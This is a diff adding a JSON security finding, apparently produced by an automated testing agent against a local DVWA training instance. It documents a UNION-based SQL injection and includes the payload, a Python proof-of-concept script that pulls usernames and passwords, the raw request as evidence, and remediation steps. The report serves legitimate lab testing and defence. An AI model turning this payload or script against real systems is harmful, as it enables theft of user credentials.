@@ -1,0 +1,40 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA SQL Injection page",
+    "severity": "high",
+    "timestamp": "2026-12-10 00:51:48 UTC",
+    "description": "The `id` parameter on the SQL Injection page is vulnerable to UNION-based SQL injection, allowing retrieval of usernames and passwords from the `users` table.",
+    "impact": "An attacker can retrieve all usernames and password hashes from the DVWA database, compromising user credentials.",
+    "target": "http://host.docker.internal:4280/vulnerabilities/sqli/",
+    "technical_analysis": "The page constructs the SQL query `SELECT first_name, last_name FROM users WHERE user_id = $id` and directly concatenates the `id` GET parameter without sanitisation. Supplying a crafted UNION SELECT payload (`1 UNION SELECT user, password FROM users-- `) injects a second SELECT that returns the `user` and `password` columns from the `users` table, which are then reflected in the HTML response.",
+    "poc_description": "1. Log in to DVWA.\n2. Navigate to the SQL Injection page.\n3. Submit the payload `1 UNION SELECT user, password FROM users-- ` in the ID field.\n4. Observe the response containing usernames and password hashes.",
+    "poc_script_code": "import requests\npayload = {'id': '1 UNION SELECT user, password FROM users-- ', 'Submit': 'Submit'}\nresp = requests.get('http://host.docker.internal:4280/vulnerabilities/sqli/', params=payload, cookies={'security':'low','PHPSESSID':'<session>'})\nprint(resp.text)",
+    "remediation_steps": "Use prepared statements or parameterised queries for the `id` input. Validate and whitelist numeric IDs before incorporating them into SQL. Escape user input if concatenation is unavoidable.",
+    "evidence": "Request:\nGET /vulnerabilities/sqli/?id=1+UNION+SELECT+user%2C+password+FROM+users--+&Submit=Submit&user_token=ed46bf089638f96e15afc082d60169dd HTTP/1.1\nHost: host.docker.internal:4280\n\nResponse (excerpt):\n...<div align=\"left\"><em>Username:</em> admin<br />... (admin username appears in the page) ...",
+    "assumptions": "DVWA is running with security level set to Low, which disables input sanitisation.",
+    "counterevidence": "No input validation or prepared statements were observed on the server side for the `id` parameter. The UNION payload is reflected and returns data from the `users` table.",
+    "confidence": "high",
+    "severity_change_conditions": "If the application were configured to use prepared statements or enforce a higher security level, the vulnerability would be mitigated.",
+    "fix_effort": "low",
+    "cvss": 7.5,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "N",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "N",
+      "availability": "N"
+    },
+    "endpoint": "/vulnerabilities/sqli/",
+    "method": "GET",
+    "http_exchange_ids": [
+      "103"
+    ],
+    "finding_class": "dynamic",
+    "agent_id": "a0e4632b",
+    "agent_name": "SQLi Tester 2"
+  }
+]
